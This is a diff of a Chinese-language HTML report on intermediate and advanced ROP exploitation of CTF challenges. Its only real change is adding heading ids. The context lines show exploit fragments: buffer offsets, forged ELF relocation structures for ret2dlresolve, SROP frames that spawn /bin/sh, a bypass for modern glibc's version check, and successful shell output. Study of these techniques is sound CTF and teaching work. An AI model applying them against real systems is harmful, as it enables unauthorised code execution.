@@ -1,7 +1,7 @@
 <!-- ========================= 第 3 章 ========================= -->
-<h1>第 3 章　中 / 高级 ROP 深度实战专题</h1>
+<h1 id="ch3">第 3 章　中 / 高级 ROP 深度实战专题</h1>
 
-<h2>3.1 选题背景与赛题条件</h2>
+<h2 id="s31">3.1 选题背景与赛题条件</h2>
 <p>基础题解决的是「有现成 system / 有 /bin/sh / 有 puts 可泄露」的舒适场景。现实题目往往三样都没有。
 本章选择两个互补方向：</p>
 <ul>
@@ -20,7 +20,7 @@
 <tr><td>smallest</td><td>x86-64</td><td>No RELRO / No Canary / NX / No PIE</td><td>仅 6 条指令；无 libc；无任何可写数据段</td></tr>
 </table>
 
-<h2>3.2 中级：ret2csu 的底层原理</h2>
+<h2 id="s32">3.2 中级：ret2csu 的底层原理</h2>
 <p><code>__libc_csu_init</code> 是 glibc 启动时用来执行 <code>.init_array</code> 的函数，由 gcc 生成，几乎所有非 PIE 的 x86-64 ELF 都带有它。
 其核心循环长这样（level5 实测反汇编）：</p>
 <pre>00000000004005c0 &lt;__libc_csu_init&gt;:
@@ -73,7 +73,7 @@
 </table>
 <div class="cap">图 3-2　一次 csu 调用的完整栈布局（7 个填充 qword 极易漏写，是本题最常见的崩溃原因）</div>
 
-<h2>3.3 中级：ret2csu 攻击链与 GDB 验证</h2>
+<h2 id="s33">3.3 中级：ret2csu 攻击链与 GDB 验证</h2>
 <p>vulnerable_function 的溢出点：<code>read(0, rbp-0x80, 0x200)</code>，偏移 = 0x80 + 8 = <b>136</b>。
 程序没有 system，但导入了 write 与 read，于是设计两阶段：</p>
 
@@ -121,7 +121,7 @@ rbp   0x1
 uid=1000(ghx) ... __PWNED__</pre>
 <div class="cap">图 3-4　ret2csu 实测成功（脚本：<code>exp_ret2csu.py</code>）</div>
 
-<h2>3.4 高级：ret2dlresolve 与延迟绑定三表</h2>
+<h2 id="s34">3.4 高级：ret2dlresolve 与延迟绑定三表</h2>
 <p>pwn200 连 <code>write/puts</code> 都没有——没有输出就无法泄露 libc。但动态链接器本身就是一个「按名字找函数」的机器，
 我们可以<b>伪装成动态链接器</b>，让它替我们解析 <code>system</code>。</p>
 
@@ -159,7 +159,7 @@ uid=1000(ghx) ... __PWNED__</pre>
 <tr><td>"/bin/sh"</td><td><code>WORK+0x200 = 0x804a300</code></td><td>作为 <code>system</code> 的参数</td></tr>
 </table>
 
-<h2>3.5 高级：伪造结构的逐字节推导</h2>
+<h2 id="s35">3.5 高级：伪造结构的逐字节推导</h2>
 <pre><span class="c"># Elf32_Rel：r_offset 随便给一个可写地址（解析成功后会把 system 地址写到这里）</span>
 struct.pack_into("&lt;II", blob, fake_reloc-WORK, WORK+0x400, (sym_index &lt;&lt; 8) | 7)
 <span class="c"># r_info = (sym_index &lt;&lt; 8) | R_386_JMP_SLOT(7)</span>
@@ -190,7 +190,7 @@ esp  0xffffcbf8
 0xffffcbf8: 0x00001de0  0xdeadbeef  0x0804a300  0x0000000a</pre>
 <div class="cap">图 3-5　进入 plt0 时栈顶为 reloc_index=0x1de0，参数与返回地址就位</div>
 
-<h2>3.6 现代 glibc 上的两个“坑”与绕过（How）</h2>
+<h2 id="s36">3.6 现代 glibc 上的两个“坑”与绕过（How）</h2>
 <p>按 ctf-wiki 的经典脚本在 Ubuntu 24.04（glibc 2.39）上运行，会在 <code>_dl_fixup</code> 内部 SIGSEGV。
 这不是「脚本抄错」，而是 glibc 在 2.34 之后加入了<b>符号版本检查</b>。反汇编/源码逻辑如下：</p>
 <pre>if (l-&gt;l_info[VERSYMIDX(DT_VERSYM)]) {
@@ -222,7 +222,7 @@ assert struct.unpack("&lt;H", raw)[0] &amp; 0x7FFF == 0</pre>
 本报告把这两个隐式契约显式化，并给出可验证的绕过。
 </div>
 
-<h2>3.7 高级：SROP 与 smallest 的信号帧利用</h2>
+<h2 id="s37">3.7 高级：SROP 与 smallest 的信号帧利用</h2>
 <p>smallest 只有 6 条指令，没有任何库：</p>
 <pre>4000b0: xor rax, rax          ; rax = 0 = read
 4000b3: mov edx, 0x400
@@ -271,7 +271,7 @@ frame2 = SigreturnFrame(rax=SYS_execve, rdi=stack_addr+str_off, rsi=0, rdx=0,
 uid=1000(ghx) ... __PWNED__</pre>
 <div class="cap">图 3-6　SROP 实测：<code>rt_sigreturn=59</code> 后直接 <code>execve("/bin/sh")</code>，随后执行 id 成功</div>
 
-<h2>3.8 多方案横向对比</h2>
+<h2 id="s38">3.8 多方案横向对比</h2>
 <table>
 <tr><th style="width:16%">维度</th><th>ret2csu</th><th>ret2dlresolve</th><th>SROP</th></tr>
 <tr><td>核心思想</td><td>复用编译器生成的通用 gadget</td><td>伪造 ELF 动态链接表</td><td>伪造内核信号帧</td></tr>
@@ -293,7 +293,7 @@ uid=1000(ghx) ... __PWNED__</pre>
 <tr><td>适用场景</td><td>需要精细控制 / 无 pwntools 环境</td><td>快速验证 / 比赛抢时间</td></tr>
 </table>
 
-<h2>3.9 实测验证</h2>
+<h2 id="s39">3.9 实测验证</h2>
 <pre>$ python3 verify_all.py
 级别        题目                              耗时      结果
 basic     ret2text                          1.3s  PASS (OK)
